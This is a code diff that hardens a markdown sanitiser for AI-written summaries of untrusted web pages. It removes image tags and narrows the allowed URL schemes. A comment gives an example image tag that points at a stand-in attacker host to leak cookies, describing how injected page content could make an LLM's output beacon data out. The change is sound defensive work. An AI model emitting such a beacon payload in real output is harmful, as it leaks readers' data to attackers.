@@ -1,10 +1,13 @@
-import "server-only";
-
 import DOMPurify from "isomorphic-dompurify";
 import { marked } from "marked";
 
 marked.setOptions({ gfm: true, breaks: true });
 
+// No <img>/<figure> — markdown summaries come from an LLM consuming an
+// untrusted page. Allowing img turns the renderer into a beacon channel:
+// `<img src="http://attacker/?cookie=…">` would pixel-fire from the
+// reader's browser. Anthropic summaries don't realistically need
+// images. Reintroduce via a server-proxied <img> if you ever do.
 const ALLOWED_TAGS = [
   "h1",
   "h2",
@@ -27,9 +30,6 @@ const ALLOWED_TAGS = [
   "b",
   "u",
   "a",
-  "img",
-  "figure",
-  "figcaption",
   "table",
   "thead",
   "tbody",
@@ -39,16 +39,7 @@ const ALLOWED_TAGS = [
   "div",
   "span",
 ];
-const ALLOWED_ATTR = [
-  "href",
-  "src",
-  "alt",
-  "title",
-  "loading",
-  "referrerpolicy",
-  "target",
-  "rel",
-];
+const ALLOWED_ATTR = ["href", "title"];
 
 /**
  * Renders user-supplied markdown to safe HTML. Used for AI summary
@@ -60,6 +51,10 @@ export function renderMarkdownToSafeHtml(md: string): string {
   return DOMPurify.sanitize(rawHtml, {
     ALLOWED_TAGS,
     ALLOWED_ATTR,
+    // Only http(s), mailto, and intra-doc anchors. Drops javascript:,
+    // data:, file:, blob: — DOMPurify's default scheme allowlist is more
+    // permissive than we want.
+    ALLOWED_URI_REGEXP: /^(https?:|mailto:|#)/i,
     FORBID_TAGS: [
       "script",
       "iframe",
@@ -69,6 +64,8 @@ export function renderMarkdownToSafeHtml(md: string): string {
       "input",
       "style",
       "link",
+      "img",
+      "figure",
     ],
     ALLOW_DATA_ATTR: false,
   });
